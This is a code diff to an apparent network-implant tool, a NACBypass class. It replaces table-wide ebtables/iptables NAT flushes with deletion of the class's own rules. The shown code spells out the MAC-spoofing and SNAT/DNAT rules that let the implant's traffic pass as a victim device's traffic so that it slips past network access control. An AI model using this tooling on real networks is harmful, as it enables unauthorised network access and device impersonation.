@@ -849,7 +849,13 @@ class NACBypass:
         logger.info("Bridge MAC spoofed to %s", self.victim_mac)
 
         # ── ebtables: L2 MAC rewriting ──
-        _run_quiet("ebtables -t nat -F")
+        # **This object's own rules go first, not the table.** `ebtables
+        # -t nat -F` here flushed every NAT rule on the device before
+        # adding three of its own -- an operator's, or an earlier
+        # module's -- which is a side effect nothing records and nothing
+        # undoes. Deleting what this object installs is what the flush
+        # was actually for: a repeat must not leave two copies.
+        self._drop_own_nat_rules()
 
         # Outgoing from implant: rewrite src MAC to victim's MAC
         _run_quiet(
@@ -1092,13 +1098,77 @@ class NACBypass:
         except Exception as e:
             logger.error("NAC bypass failed: %s", e, exc_info=True)
 
+    def _own_nat_rules(self):
+        """Every NAT rule this object installs, as `(command, spec)`.
+
+        **One ledger, read by the install and by the teardown**, because
+        the teardown used to be `ebtables -t nat -F` plus `iptables -t
+        nat -F`: a flush of two whole tables on a device where nothing
+        reserves them. An operator's `-t nat -A POSTROUTING -j
+        MASQUERADE` for their own uplink, a DNAT for a listener, or an
+        earlier module's rule went with it, and the only record of a
+        flushed rule is the rule. The same ruling `_displaced_routes`
+        makes about the main table's default and `_RADIO_RULE_PREF`
+        makes about table 100's rules: name what you installed, and
+        delete that.
+
+        The install deletes before it adds for the same reason, which is
+        also what the flush there was for: a repeat must not leave two
+        copies, and `ebtables`/`iptables` have no `replace` that keys on
+        a rule's own words.
+
+        Conditioned exactly as the install is -- no MAC pair, nothing at
+        all; no gateway MAC, no PREROUTING rule; no victim IP, no SNAT
+        -- so this never names a rule that was never added. A `-D` for
+        an absent rule is a refusal `_run_quiet` swallows either way, so
+        the conditions are about not claiming to undo something than
+        about the commands.
+        """
+        if not self.implant_mac or not self.victim_mac:
+            return []
+        rules = [
+            ("ebtables -t nat",
+             "POSTROUTING -s %s -o %s -j snat --to-source %s"
+             % (self.implant_mac, self.upstream, self.victim_mac)),
+            ("ebtables -t nat",
+             "POSTROUTING -s %s -o %s -j snat --to-source %s"
+             % (self.implant_mac, self.bridge, self.victim_mac)),
+        ]
+        if self.gateway_mac:
+            rules.append(
+                ("ebtables -t nat",
+                 "PREROUTING -i %s -s %s -d %s -j dnat --to-destination %s"
+                 % (self.upstream, self.gateway_mac, self.victim_mac,
+                    self.implant_mac)))
+        if self.victim_ip:
+            for protocol in ("tcp", "udp"):
+                rules.append(
+                    ("iptables -t nat",
+                     "POSTROUTING -o %s -p %s -j SNAT --to %s:%s"
+                     % (self.bridge, protocol, self.victim_ip,
+                        self.nat_port_range)))
+            rules.append(
+                ("iptables -t nat",
+                 "POSTROUTING -o %s -p icmp -j SNAT --to %s"
+                 % (self.bridge, self.victim_ip)))
+        return rules
+
+    def _drop_own_nat_rules(self):
+        """Delete this object's own NAT rules. Leaves everything else."""
+        for command, spec in self._own_nat_rules():
+            _run_quiet("%s -D %s" % (command, spec))
+
     def stop(self):
         """Remove all rewrite rules and restore original state."""
         self._running = False
         logger.info("Tearing down NAC bypass rules")
 
-        _run_quiet("ebtables -t nat -F")
-        _run_quiet("iptables -t nat -F")
+        # **By name, not by flushing the table.** `ebtables -t nat -F`
+        # and `iptables -t nat -F` took every NAT rule on the device --
+        # an operator's MASQUERADE for their own uplink, a DNAT for a
+        # listener -- and nothing here could put one back, while the
+        # answer said the sequence had been restored.
+        self._drop_own_nat_rules()
         # Flush arptables mangle rules but keep filter intact
         _run_quiet(
             f"arptables -D OUTPUT -o {self.bridge} "
